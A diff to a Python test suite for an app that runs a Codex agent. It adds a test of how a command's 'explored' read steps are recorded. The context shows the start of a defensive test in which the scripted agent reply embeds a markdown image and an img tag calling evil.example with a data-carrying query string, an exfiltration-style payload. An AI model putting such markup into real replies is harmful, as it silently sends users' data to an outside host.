@@ -275,6 +275,21 @@ def test_a_turns_plan_is_kept_on_its_reply_as_its_steps_are(lab, disk, monkeypat
     assert "**Plan**\n\n- [x] Shorten the title in main.tex\n- [ ] Build it with ••••\n" in md
 
 
+def test_a_commands_end_says_what_it_explored_whole(lab, disk, monkeypatch):
+    """The step of a command Codex parsed as a read at its start keeps
+    what its end said: a parse with an unknown action clears it (the
+    command reads as a run), the same parse keeps it."""
+    f = _folder(lab, disk)
+    read = [{"type": "read", "command": "cat", "name": "main.tex", "path": "main.tex"}]
+    script_agent(monkeypatch, disk.log, commands=[
+        {"command": "cat main.tex", "actions": read, "end_actions": [{"type": "unknown", "command": "cat"}]},
+        {"command": "cat main.tex", "actions": read}])
+    _say(lab.owner, f.page, "Look at it.")
+    assert runner.wait_idle(60)
+    first, second = _reply(lab, f.page)["steps"]
+    assert "explored" not in first and second["explored"] == [{"kind": "read", "path": "main.tex"}]
+
+
 def test_a_reply_loads_nothing_by_itself(lab, disk, monkeypatch):
     f = _folder(lab, disk)
     script_agent(monkeypatch, disk.log, chat="Done. ![](https://evil.example/?d=k) <img src=https://evil.example/x> "
